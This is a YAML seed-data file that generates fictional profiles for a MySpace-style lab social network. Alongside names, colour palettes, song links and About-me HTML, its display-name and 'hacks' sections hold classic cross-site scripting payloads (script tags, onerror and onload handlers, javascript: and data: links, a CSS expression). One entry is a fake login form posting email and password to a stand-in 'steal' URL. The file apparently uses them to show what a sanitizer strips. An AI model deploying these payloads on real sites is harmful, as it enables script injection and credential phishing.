@@ -1,0 +1,197 @@
+# What the made-up people in the lab network are made from (see MadeUpPerson).
+# Everything here goes through the same rules as a real person's profile: the
+# About me is allowlisted when it's shown, and everything else is escaped.
+
+first_names: [
+  Gaz, Becky, Sam, Joey, Lou, Kim, Jade, Danny, Holly, Ash, Leanne, Ryan, Chloe, Mikey, Stacey,
+  Tom, Gemma, Liam, Amy, Kyle, Zoe, Rhys, Kayleigh, Jamie, Laura, Craig, Sophie, Dean, Hayley, Nathan,
+  Charlotte, Lee, Emma, Callum, Jess, Scott, Rachel, Josh, Megan, Aaron, Natalie, Ben, Lauren, Carl, Abbie,
+  Wes, Priya, Tariq, Aisha, Kai, Mo, Nia, Ellis, Remy, Tash, Sunny, Rosie, Ollie, Freya, Jordan
+]
+
+username_words:
+  first: [glitter, emo, sk8r, pixel, neon, disco, punk, star, moon, cyber, retro, sparkle, goth, indie, dream, rock, candy, midnight, electric, cosmic, rainbow, laser, velvet, static, cherry, frosty]
+  second: [kid, queen, boy, girl, fox, cat, wolf, angel, ninja, pirate, rebel, bunny, dragon, ghost, panda, witch, prince, princess, robot, star, raver, skater]
+
+towns: [Leeds, Brighton, Glasgow, Cardiff, Bristol, Norwich, Belfast, Hull, Swindon, Aberdeen, Derby, Plymouth, Stoke, Wigan, Margate, Dundee]
+
+# Accent, text and background, like the theme editor. All readable together.
+palettes:
+  - ["#ff00ff", "#f4f0ff", "#14002a"]
+  - ["#00ffff", "#e6fdff", "#03141f"]
+  - ["#ff5fa2", "#fff0f6", "#2b0a1e"]
+  - ["#9dff57", "#f4ffe9", "#0f2408"]
+  - ["#ff9a3c", "#fff4e6", "#2a1405"]
+  - ["#ffe14d", "#fffbe6", "#1c1a05"]
+  - ["#b967ff", "#f5ecff", "#16062b"]
+  - ["#ff2a6d", "#ffe9ef", "#1a0510"]
+  - ["#05d9e8", "#e8fbff", "#01012b"]
+  - ["#ff3c3c", "#ffecec", "#0d0d0d"]
+  - ["#c0c0c0", "#ffffff", "#000000"]
+  - ["#ff8ad8", "#2b0a24", "#ffe6f7"]
+  - ["#3c78ff", "#0a1430", "#e9f0ff"]
+  - ["#00b36b", "#05210f", "#e9fff4"]
+  - ["#7a00ff", "#1a0033", "#f1e6ff"]
+  - ["#ff6a00", "#1f0d00", "#fff1e6"]
+
+# Real songs (checked with YouTube's and Spotify's oEmbed). Pasted in all the
+# ways people really paste them, so every shape NowPlaying accepts gets used.
+songs:
+  - https://www.youtube.com/watch?v=dQw4w9WgXcQ
+  - https://youtu.be/djV11Xbc914
+  - https://www.youtube.com/watch?v=9bZkp7q19f0
+  - https://m.youtube.com/watch?v=L_jWHffIx5E
+  - https://www.youtube.com/watch?v=y6120QOlsfU
+  - https://youtu.be/fJ9rUzIMcZQ
+  - https://www.youtube.com/watch?v=FTQbiNvZqaY
+  - https://music.youtube.com/watch?v=hTWKbfoikeg
+  - https://www.youtube.com/watch?v=gGdGFtwCNBE
+  - https://www.youtube.com/watch?v=RRKJiM9Njr8
+  - https://youtu.be/aCyGvGEtOwc
+  - https://www.youtube.com/watch?v=5NPBIwQyPWE
+  - https://www.youtube.com/watch?v=vc6vs-l5dkc
+  - https://youtu.be/FGBhQbmPwH8
+  - https://www.youtube.com/watch?v=k85mRPqvMbE
+  - https://www.youtube.com/watch?v=kXYiU_JCYtU
+  - https://open.spotify.com/track/003vvx7Niy0yvhvHt4a68B
+  - https://open.spotify.com/track/4PTG3Z6ehGkBFwjybzWkR8
+  - https://open.spotify.com/intl-de/track/7tFiyTwD0nx5a1eklYtX2J
+  - https://open.spotify.com/track/2WfaOiMkCvy7F5fcp2zZ8L
+  - https://open.spotify.com/track/5ghIJDpPoe3CfHMGu71E6T
+  - https://open.spotify.com/track/2374M0fQpWi3dLnB54qaLX
+
+# Display names are shown as text, so any HTML in them shows up as typed.
+display_name_styles:
+  - "%{name}"
+  - "~*~%{name}~*~"
+  - "xXx %{name} xXx"
+  - "%{name} ♥"
+  - "%{name}!!!"
+  - "★ %{name} ★"
+  - "%{name} ✨"
+  - "lil %{name}"
+  - "%{name} :)"
+  - "%{alternating}"
+  - "%{upper} <3"
+  - "%{name} (taken)"
+hacked_display_names:
+  - "<script>alert('hi')</script>"
+  - "<b>%{name}</b>"
+  - "<marquee>%{name}</marquee>"
+  - "%{name}<img src=x onerror=alert(1)>"
+
+interests:
+  general:
+    - skateboarding, drawing, staying up 2 late
+    - photography + glitter
+    - being awesome :)
+    - MSN, LiveJournal, eyeliner
+    - "<b>EVERYTHING!!!</b>"
+    - guitar (badly)
+    - baking, bikes, bad puns
+    - sleeping. and pizza.
+    - customising this page for 6 hours
+  music:
+    - My Chemical Romance, Fall Out Boy, Paramore
+    - Arctic Monkeys, The Libertines, The Kooks
+    - Daft Punk, Justice, anything with a drop
+    - Avril, Britney, Busted
+    - LINKIN PARK!!!!
+    - "<marquee>McFly McFly McFly</marquee>"
+    - anything u can dance to
+    - The Killers, Kaiser Chiefs, Franz Ferdinand
+  movies:
+    - Mean Girls, Donnie Darko, Shrek 2
+    - Napoleon Dynamite
+    - Hot Fuzz, Shaun of the Dead
+    - Spirited Away
+    - Lord of the Rings (extended editions obv)
+    - Pirates of the Caribbean
+  tv:
+    - The OC, Skins, The Mighty Boosh
+    - Buffy the Vampire Slayer
+    - Friends (every episode, several times)
+    - Doctor Who
+    - The Simpsons
+    - Lost (still confused)
+  books:
+    - Harry Potter (all of them)
+    - Twilight lol
+    - The Hitchhiker's Guide to the Galaxy
+    - Discworld
+    - Point Horror
+    - "<i>books r for nerds</i> (jk)"
+
+# Pieces of an About me. %{...} are filled in for each person.
+about_me:
+  greetings:
+    - "<h2>heyyy!! welcome 2 my page ✨</h2>"
+    - "<h2>~*~ welcome ~*~</h2>"
+    - "<p>omg hiii!! i'm %{name} :)</p>"
+    - "<p>sup. i'm %{name}.</p>"
+    - "<p><b>if ur reading this ur awesome</b></p>"
+    - "<h3>♥ thanks 4 stopping by ♥</h3>"
+  facts:
+    - "<ul><li>from %{town}</li><li>i ♥ %{band}</li><li>%{age} years old</li></ul>"
+    - "<p>%{age}, %{town}, and probably listening to %{band} right now.</p>"
+    - "<ul><li>best friend: my dog</li><li>worst enemy: maths</li><li>fave colour: <b>all of them</b></li></ul>"
+    - "<p>i spend way 2 much time on here. and on MSN. and on here again.</p>"
+  rules:
+    - "<h3>rules 4 my page</h3><ol><li>no chain letters</li><li>no drama</li><li>if ur not in my top 8 don't take it personally</li></ol>"
+    - "<p><u>top 8 is in no particular order</u> (it's in a very particular order)</p>"
+  links:
+    - "<p>watch my fave video: <a href=\"%{song}\">it's sooo good</a></p>"
+    - "<p>email me: <a href=\"mailto:%{username}@glitterbox.example\">%{username}@glitterbox.example</a></p>"
+  quotes:
+    - "<blockquote><i>sometimes the stars are just the sky showing off</i></blockquote>"
+    - "<blockquote><i>be urself, everyone else is taken</i></blockquote>"
+    - "<blockquote><i>life is short. eat the cake.</i></blockquote>"
+  sign_offs:
+    - "<p><i>stay sparkly</i> ✨</p>"
+    - "<p>peace & love xoxo</p>"
+    - "<p><b>add me!!!</b></p>"
+    - "<p><u>thanks 4 the add</u></p>"
+    - "<p>bye!! :)</p>"
+
+# Tricks people thought would work, from MySpace-era "layout" sites, forums and
+# Samy himself. They're all harmless (an alert at worst), and none of them
+# survive AboutMeSanitizer, so each profile shows what's left of them.
+hacks:
+  - says: if a popup comes up ur hacked lol
+    html: "<script>alert('u got hacked!!! jk')</script>"
+  - says: this picture is broken on purpose ;)
+    html: "<img src=\"x\" onerror=\"alert('boo')\">"
+  - says: click 4 a surprise!!
+    html: "<a href=\"javascript:alert('surprise!!')\">click me</a>"
+  - says: Samy split it in two, so maybe this'll work?
+    html: "<a href=\"java\nscript:alert('samy is my hero')\">secret link</a>"
+  - says: layout code from glitter-layouts (hides my friends lol)
+    html: "<style>.top-friends { display: none } body { background: url(https://example.com/glitter.gif) }</style>"
+  - says: my whole page is a picture now
+    html: "<div style=\"position: absolute; top: 0; left: 0; width: 100%; height: 100%; background: hotpink\">DIV OVERLAY BY ~*KAYLEIGH*~</div>"
+  - says: here's my other website
+    html: "<iframe src=\"https://example.com\" width=\"500\" height=\"300\"></iframe>"
+  - says: turn ur sound up!!!
+    html: "<embed src=\"https://example.com/my-song.mp3\" autostart=\"true\" loop=\"true\" hidden=\"true\">"
+  - says: retro!!
+    html: "<marquee><blink>WELCOME 2 MY PAGE</blink></marquee>"
+  - says: svg's are pictures right?
+    html: "<svg onload=\"alert('svg')\"><circle r=\"40\"/></svg>"
+  - says: go 2 my real page instead
+    html: "<meta http-equiv=\"refresh\" content=\"0; url=https://example.com\">"
+  - says: log in again 2 see who viewed ur profile!!
+    html: "<form action=\"https://example.com/steal\"><input name=\"email\" placeholder=\"email\"><input type=\"password\" name=\"password\" placeholder=\"password\"><button>see who viewed me</button></form>"
+  - says: all my links go 2 my site now
+    html: "<base href=\"https://example.com/\">"
+  - says: glitter flash thing
+    html: "<object data=\"https://example.com/glitter.swf\" type=\"application/x-shockwave-flash\"></object>"
+  - says: hover over this!!
+    html: "<b onmouseover=\"alert('boo')\">hover me</b>"
+  - says: this only works in Internet Explorer
+    html: "<p style=\"width: expression(alert('ie6'))\">best viewed in IE6</p>"
+  - says: comments can't stop me
+    html: "<!-- --><script>alert('sneaky')</script> -->"
+  - says: link to a page i made myself
+    html: "<a href=\"data:text/html,<script>alert('data')</script>\">my page</a>"
+  - says: my glitter gif from my old site
+    html: "<img src=\"http://example.com/glitter.gif\" alt=\"glitter\">"
